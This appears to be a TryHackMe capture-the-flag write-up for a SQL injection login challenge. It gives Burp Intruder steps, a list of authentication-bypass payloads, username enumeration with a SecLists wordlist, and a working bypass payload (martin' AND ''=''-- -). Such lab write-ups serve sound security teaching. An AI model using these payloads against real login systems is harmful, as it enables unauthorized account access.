@@ -1,0 +1,188 @@
+## Lesson Earned? _ TryHackMe
+
+## Tools Used
+
+* **Burp Suite** (Community or Professional)
+* **Nmap**
+* **Browser** (Firefox/Chrome)
+* **Wordlist from SecLists**
+* **TryHackMe VPN connected**
+
+## STEP 1: Reconnaissance with Nmap
+
+Run an aggressive scan to find open ports:
+nmap -A -T4 <Target-IP>
+
+> This will scan all ports, service versions, OS detection, etc.
+
+### Result:
+
+* Port `80` is open → Web server is active.
+
+
+## STEP 2: Web Page Inspection
+
+* Open your browser.
+* Go to: `http://<Target-IP>`
+* You’ll see a **login page**.
+
+Try logging in with any random/default credentials:
+
+Username: admin
+Password: admin123
+
+You’ll get an error saying: **"Invalid username and password."**
+
+This means we might have a vulnerable login form.
+
+##  STEP 3: Using Burp Suite for SQL Injection
+
+###  1. Setup Burp Suite:
+
+* Open Burp Suite
+* Go to **Proxy > Intercept > Intercept is ON**
+* Configure your browser to use **127.0.0.1:8080** as proxy.
+* Open the target login page in the browser.
+
+
+### 2. Capture the Login Request:
+
+* Fill in dummy credentials like:
+
+  Username: test
+  Password: test123
+
+* Click **Login**.
+* Burp will capture the HTTP request.
+
+It will look like this:
+
+POST /login HTTP/1.1
+Host: <Target-IP>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: xx
+
+username=test&password=test123
+
+Click **Forward** to send the request.
+
+
+###  3. Send to Intruder:
+
+* Right-click the captured request.
+* Click **Send to Intruder**.
+* Go to the **Intruder** tab.
+* Set the attack type to **Sniper** or **Battering ram**.
+* In the **Positions** tab, clear auto-selected payloads.
+* Highlight the **`username`** parameter only:
+
+  
+  username=§test§&password=test123
+
+
+Click **Add §** to wrap around `test`.
+
+
+### 4. Choose Payloads:
+
+* Go to **Payloads** tab.
+* Select **Payload Set 1**.
+* Paste SQL Injection payloads like:
+
+```sql
+admin' OR '1'='1
+' OR 1=1--
+' OR '1'='1'--
+admin' -- 
+admin' AND '1'='1
+admin' AND ''=''
+' OR '2'='2'--
+' OR ''=''
+```
+
+> You can also load a **wordlist** from `/usr/share/seclists/Fuzzing/SQLi.txt` or similar.
+
+
+###  5. Start Attack:
+
+* Click **Start Attack**.
+* Monitor **Length/Status** of each response.
+
+If one of the payloads gives a **different length/status**, that might be a successful injection.
+
+In this case, the payload:
+
+```sql
+' OR '2'='2'--
+
+returns an **error** instead of success. That shows SQL injection is present, but not bypassing successfully.
+
+
+##  STEP 4: Brute Force Valid Username
+
+Let’s try to find a real valid username using **Burp Intruder** again.
+
+### New Setup:
+
+* This time highlight the `username` field only.
+* Use **Sniper** mode.
+* Use a username wordlist, for example:
+
+/usr/share/seclists/Usernames/top-usernames-shortlist.txt
+
+> Payload example:
+
+```plaintext
+martin
+john
+test
+admin
+guest
+
+* Keep password as any dummy value (`password=xyz123`)
+* Start the attack.
+
+ You'll notice **`martin`** gives a different response. That is the **valid username**.
+
+
+##  STEP 5: Final Login Bypass Payload
+
+Now that we know the **username is valid**, we can craft a **logical SQL injection** to bypass the password check.
+
+Use this payload in the username field:
+
+```sql
+martin' AND ''=''-- -
+
+Keep the password field anything random.
+
+Explanation:
+
+* `AND ''=''` is always true
+* `-- -` comments out the rest of the query
+
+This payload **bypasses** the password check and logs you in successfully.
+
+##  STEP 6: Get the Flag
+
+* After successful login, the dashboard loads.
+* You will see the **flag on the page** (e.g., `THM{lesson_learned_sql}`).
+
+
+## Key Lessons from this Challenge
+
+1. SQL Injection is still common on login forms.
+2. `OR '1'='1'` is a classic payload but can be **unstable** in production apps.
+3. `AND ''=''` is safer and more **predictable** for Boolean-based injection.
+4. Use tools like **Burp Intruder** and **SecLists** to automate testing.
+5. Always test carefully — wrong payloads might cause crashes or missed flags.
+
+
+##  Summary of Useful Tools
+
+| Tool       | Purpose                                 |
+| ---------- | --------------------------------------- |
+| Nmap       | Port & Service Discovery                |
+| Burp Suite | Intercept Requests, Modify, Fuzz Inputs |
+| SecLists   | Wordlists for usernames & payloads      |
+| Browser    | Interface Interaction                   |
